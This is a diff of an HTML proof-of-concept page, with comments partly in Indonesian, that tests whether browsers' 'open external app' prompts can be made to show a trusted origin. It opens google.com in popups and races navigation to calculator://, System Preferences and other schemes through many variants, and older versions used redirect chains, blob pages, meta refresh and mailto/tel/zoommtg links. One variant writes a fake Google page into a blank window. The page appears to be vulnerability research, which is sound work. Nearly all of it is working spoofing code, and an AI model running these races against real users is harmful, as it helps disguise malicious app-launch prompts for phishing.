@@ -2,61 +2,48 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>Protocol Race — Redirect Chain Variants</title>
+<title>window.open Calculator Race</title>
 <style>
 body { font-family: system-ui; background: #111; color: #eee; padding: 20px; }
-button { padding: 10px 20px; font-size: 14px; margin: 6px; cursor: pointer; background: #333; color: #fff; border: 1px solid #555; border-radius: 6px; }
+button { padding: 12px 24px; font-size: 15px; margin: 6px; cursor: pointer; background: #333; color: #fff; border: 1px solid #555; border-radius: 6px; }
 button:hover { background: #444; }
-#log { background: #1a1a1a; padding: 12px; margin-top: 16px; font-family: monospace; font-size: 12px; white-space: pre-wrap; max-height: 300px; overflow-y: auto; border: 1px solid #333; }
-h3 { color: #0af; margin-top: 20px; }
-.note { color: #888; font-size: 12px; }
+#log { background: #1a1a1a; padding: 12px; margin-top: 16px; font-family: monospace; font-size: 12px; white-space: pre-wrap; max-height: 400px; overflow-y: auto; border: 1px solid #333; }
+h3 { color: #0af; }
+.note { color: #999; font-size: 13px; }
 </style>
 </head>
 <body>
-<h2>Protocol Race — Redirect Chain & History Variants</h2>
+<h2>window.open → Google → Calculator Protocol Race</h2>
+<p class="note">Open google.com dulu, lalu race navigate ke calculator:// scheme.<br>
+Cek apakah Chrome prompt "Open Calculator?" nunjukin google.com sebagai origin.</p>
 
-<h3>G: Rapid location cycling (trusted → protocol → trusted → protocol)</h3>
-<p class="note">Race the browser's protocol handler detection with rapid URL changes</p>
-<button onclick="testG(3)">G1: 3 cycles</button>
-<button onclick="testG(5)">G2: 5 cycles</button>
-<button onclick="testG(10)">G3: 10 cycles</button>
+<h3>macOS Calculator schemes</h3>
+<button onclick="race('calculator://', 2000)">calculator:// (2s)</button>
+<button onclick="race('calculator://', 500)">calculator:// (500ms)</button>
+<button onclick="race('calculator://', 5000)">calculator:// (5s)</button>
 
-<h3>H: history.pushState + protocol navigate</h3>
-<p class="note">Push trusted URL to history, then navigate to protocol — check if prompt shows pushed URL</p>
-<button onclick="testH()">H1: pushState spoof</button>
+<h3>Alternatif schemes yang buka app</h3>
+<button onclick="race('x-apple.systempreferences://', 2000)">System Preferences (2s)</button>
+<button onclick="race('dict://', 2000)">Dictionary (2s)</button>
+<button onclick="race('x-apple-ql-magic://', 2000)">Quick Look (2s)</button>
 
-<h3>I: Popup + opener.location race</h3>
-<p class="note">Open popup, popup navigates opener to protocol while showing trusted content</p>
-<button onclick="testI()">I1: reverse direction</button>
+<h3>Method variants — calculator://</h3>
+<button onclick="raceReplace(2000)">location.replace (2s)</button>
+<button onclick="raceAssign(2000)">location.assign (2s)</button>
+<button onclick="raceHref(2000)">location.href = (2s)</button>
+<button onclick="raceAnchor(2000)">anchor click (2s)</button>
+<button onclick="raceBlank(2000)">about:blank → write → calc (2s)</button>
+<button onclick="raceMulti()">Multi-window fan-out</button>
 
-<h3>J: Meta refresh + protocol</h3>
-<p class="note">Page with meta refresh to trusted, but JS fires protocol before refresh</p>
-<button onclick="testJ()">J1: meta refresh race</button>
-
-<h3>K: Blob URL with protocol redirect</h3>
-<p class="note">Create blob URL that looks trusted, navigate to protocol from blob context</p>
-<button onclick="testK()">K1: blob → protocol</button>
-
-<h3>L: Service Worker interception (if registered)</h3>
-<p class="note">SW intercepts navigation, returns trusted response, then client navigates to protocol</p>
-<button onclick="testL()">L1: SW intercept race</button>
-
-<h3>M: window.open + postMessage coordination</h3>
-<p class="note">Opener and popup coordinate via postMessage to trigger protocol at exact moment</p>
-<button onclick="testM()">M1: coordinated race</button>
-
-<h3>N: Multiple popups + protocol fan-out</h3>
-<p class="note">Open multiple windows to trusted sites, then race all to protocol simultaneously</p>
-<button onclick="testN()">N1: fan-out (3 windows)</button>
+<h3>Rapid fire (stress test prompt UI)</h3>
+<button onclick="rapidFire(3)">3x rapid</button>
+<button onclick="rapidFire(5)">5x rapid</button>
 
 <div id="log"></div>
 
 <script>
 var TRUSTED = 'https://www.google.com';
-
-function getProto() {
-  return 'mailto:test@example.com?subject=Security%20Test&body=PoC';
-}
+var CALC = 'calculator://';
 
 function log(msg) {
   var el = document.getElementById('log');
@@ -64,187 +51,116 @@ function log(msg) {
   el.scrollTop = el.scrollHeight;
 }
 
-// G: Rapid cycling — confuse protocol detection state machine
-function testG(cycles) {
-  var proto = getProto();
-  log('G: rapid cycling ' + cycles + 'x between trusted and protocol');
+// Base: window.open google → delay → location = calculator://
+function race(scheme, delay) {
+  log('open ' + TRUSTED + ' → ' + delay + 'ms → ' + scheme);
+  var w = window.open(TRUSTED, '_blank');
+  if (!w) { log('BLOCKED: popup'); return; }
+  setTimeout(function() {
+    try { w.location = scheme; log('navigated → ' + scheme); }
+    catch(e) { log('error: ' + e.message); }
+  }, delay);
+}
+
+// location.replace
+function raceReplace(delay) {
+  log('replace: open google → ' + delay + 'ms → calculator');
   var w = window.open(TRUSTED, '_blank');
   if (!w) { log('BLOCKED'); return; }
-  var i = 0;
-  var iv = setInterval(function() {
-    try {
-      if (i % 2 === 0) {
-        w.location = proto;
-        log('G: cycle ' + (i+1) + ' → protocol');
-      } else {
-        w.location = TRUSTED;
-        log('G: cycle ' + (i+1) + ' → trusted');
-      }
-    } catch(e) {
-      log('G: error at cycle ' + (i+1) + ': ' + e.message);
-    }
-    i++;
-    if (i >= cycles * 2) {
-      clearInterval(iv);
-      log('G: done cycling');
-    }
-  }, 100);
+  setTimeout(function() {
+    try { w.location.replace(CALC); log('replaced → calc'); }
+    catch(e) { log('error: ' + e.message); }
+  }, delay);
 }
 
-// H: pushState fake URL then navigate to protocol
-function testH() {
-  var proto = getProto();
-  log('H: pushState ' + TRUSTED + ' then navigate to protocol');
-  var w = window.open('about:blank', '_blank');
+// location.assign
+function raceAssign(delay) {
+  log('assign: open google → ' + delay + 'ms → calculator');
+  var w = window.open(TRUSTED, '_blank');
   if (!w) { log('BLOCKED'); return; }
   setTimeout(function() {
-    try {
-      // Can't pushState cross-origin, so test with same-origin first
-      // then use document.title trick
-      w.document.title = 'Google';
-      log('H: set title to Google');
-      w.location = proto;
-      log('H: navigated to protocol — check prompt origin display');
-    } catch(e) {
-      log('H: error: ' + e.message);
-    }
-  }, 500);
+    try { w.location.assign(CALC); log('assigned → calc'); }
+    catch(e) { log('error: ' + e.message); }
+  }, delay);
 }
 
-// I: Reverse — popup navigates opener to protocol
-function testI() {
-  var proto = getProto();
-  log('I: open trusted, let it try to navigate us to protocol via opener');
-  // Since we can't inject JS into google.com, simulate with about:blank
+// location.href
+function raceHref(delay) {
+  log('href: open google → ' + delay + 'ms → calculator');
+  var w = window.open(TRUSTED, '_blank');
+  if (!w) { log('BLOCKED'); return; }
+  setTimeout(function() {
+    try { w.location.href = CALC; log('href → calc'); }
+    catch(e) { log('error: ' + e.message); }
+  }, delay);
+}
+
+// anchor click with named target
+function raceAnchor(delay) {
+  var name = 'calc_' + Date.now();
+  log('anchor: target=' + name + ' → google → ' + delay + 'ms → calculator');
+  var a1 = document.createElement('a');
+  a1.href = TRUSTED; a1.target = name; a1.click();
+  setTimeout(function() {
+    var a2 = document.createElement('a');
+    a2.href = CALC; a2.target = name; a2.click();
+    log('anchor clicked → calc');
+  }, delay);
+}
+
+// about:blank → write fake google → navigate to calc
+function raceBlank(delay) {
+  log('blank: open about:blank → fake google → ' + delay + 'ms → calculator');
   var w = window.open('about:blank', '_blank');
   if (!w) { log('BLOCKED'); return; }
   try {
     w.document.write(
-      '<html><body><script>' +
-      'setTimeout(function(){' +
-      '  try { window.opener.location = "' + proto + '"; }' +
-      '  catch(e) { document.title = "blocked: " + e.message; }' +
-      '}, 1000);' +
-      '<\/script><p>Popup will navigate opener in 1s...</p></body></html>'
+      '<html><head><title>Google</title></head>' +
+      '<body style="background:#fff;padding:40px;font-family:arial">' +
+      '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_272x92dp.png" width="272">' +
+      '<p style="color:#333">Loading...</p></body></html>'
     );
     w.document.close();
-    log('I: popup created, waiting for reverse navigation...');
-  } catch(e) {
-    log('I: write error: ' + e.message);
-  }
+    log('wrote fake google content');
+  } catch(e) { log('write error: ' + e.message); }
+  setTimeout(function() {
+    try { w.location = CALC; log('navigated → calc'); }
+    catch(e) { log('error: ' + e.message); }
+  }, delay);
 }
 
-// J: Create page with meta refresh + protocol race
-function testJ() {
-  var proto = getProto();
-  log('J: meta refresh to trusted + JS protocol race');
-  var w = window.open('about:blank', '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  try {
-    w.document.write(
-      '<html><head>' +
-      '<meta http-equiv="refresh" content="3;url=' + TRUSTED + '">' +
-      '<title>Loading Google...</title>' +
-      '</head><body>' +
-      '<p>Redirecting to Google...</p>' +
-      '<script>setTimeout(function(){ location = "' + proto + '"; }, 1500);<\/script>' +
-      '</body></html>'
-    );
-    w.document.close();
-    log('J: meta refresh in 3s, JS protocol in 1.5s — race!');
-  } catch(e) {
-    log('J: error: ' + e.message);
-  }
-}
-
-// K: Blob URL → protocol
-function testK() {
-  var proto = getProto();
-  log('K: blob URL with protocol navigation');
-  var html = '<html><head><title>Google</title></head><body style="background:#fff;padding:40px;font-family:arial">' +
-    '<h1 style="color:#4285f4">Google</h1>' +
-    '<p>Loading secure content...</p>' +
-    '<script>setTimeout(function(){ location = "' + proto + '"; }, 2000);<\/script>' +
-    '</body></html>';
-  var blob = new Blob([html], {type: 'text/html'});
-  var url = URL.createObjectURL(blob);
-  log('K: blob URL created: ' + url.substring(0, 40) + '...');
-  var w = window.open(url, '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  log('K: opened blob, protocol nav in 2s — check origin in prompt');
-}
-
-// L: SW registration (needs HTTPS + same-origin server)
-function testL() {
-  log('L: Service Worker test requires HTTPS server. Skipping in file:// context.');
-  log('L: Deploy to localhost with HTTPS to test SW interception → protocol race');
-}
-
-// M: postMessage coordinated race
-function testM() {
-  var proto = getProto();
-  log('M: coordinated postMessage race');
-  var w = window.open('about:blank', '_blank');
-  if (!w) { log('BLOCKED'); return; }
-  try {
-    w.document.write(
-      '<html><body>' +
-      '<script>' +
-      'window.addEventListener("message", function(e) {' +
-      '  if (e.data === "GO") { location = "' + proto + '"; }' +
-      '});' +
-      '<\/script>' +
-      '<p>Waiting for signal...</p></body></html>'
-    );
-    w.document.close();
-    log('M: popup waiting for GO signal');
-    // First navigate popup to trusted
-    setTimeout(function() {
-      w.location = TRUSTED;
-      log('M: navigated popup to trusted');
-    }, 500);
-    // Then send GO signal (will fail cross-origin, but test the flow)
-    setTimeout(function() {
-      try {
-        w.postMessage('GO', '*');
-        log('M: sent GO — will fail if cross-origin');
-      } catch(e) {
-        log('M: postMessage failed (expected cross-origin): ' + e.message);
-        // Fallback: direct navigation
-        w.location = proto;
-        log('M: fallback direct navigation to protocol');
-      }
-    }, 3000);
-  } catch(e) {
-    log('M: error: ' + e.message);
-  }
-}
-
-// N: Fan-out — multiple windows simultaneously
-function testN() {
-  var proto = getProto();
-  log('N: opening 3 windows to trusted, then racing all to protocol');
+// Multi-window: 3 windows to google, all race to calculator
+function raceMulti() {
+  log('multi: 3 windows → google → 2s → all to calculator');
   var wins = [];
   for (var i = 0; i < 3; i++) {
     var w = window.open(TRUSTED, '_blank');
     if (w) wins.push(w);
   }
-  log('N: opened ' + wins.length + ' windows');
+  log('opened ' + wins.length + ' windows');
   setTimeout(function() {
-    var protos = [
-      'mailto:test@example.com?subject=Test1',
-      'tel:+1234567890',
-      'zoommtg://zoom.us/join?confno=123'
-    ];
-    for (var i = 0; i < wins.length; i++) {
-      try {
-        wins[i].location = protos[i] || proto;
-        log('N: window ' + i + ' → ' + (protos[i] || proto));
-      } catch(e) {
-        log('N: window ' + i + ' error: ' + e.message);
-      }
-    }
-  }, 2500);
+    wins.forEach(function(w, i) {
+      try { w.location = CALC; log('window ' + i + ' → calc'); }
+      catch(e) { log('window ' + i + ' error: ' + e.message); }
+    });
+  }, 2000);
+}
+
+// Rapid fire: open+calc in quick succession
+function rapidFire(count) {
+  log('rapid: ' + count + 'x open google → 100ms → calc');
+  for (var i = 0; i < count; i++) {
+    (function(idx) {
+      setTimeout(function() {
+        var w = window.open(TRUSTED, '_blank');
+        if (!w) { log('rapid ' + idx + ': BLOCKED'); return; }
+        setTimeout(function() {
+          try { w.location = CALC; log('rapid ' + idx + ' → calc'); }
+          catch(e) { log('rapid ' + idx + ' error: ' + e.message); }
+        }, 100);
+      }, idx * 300);
+    })(i);
+  }
 }
 </script>
 </body>
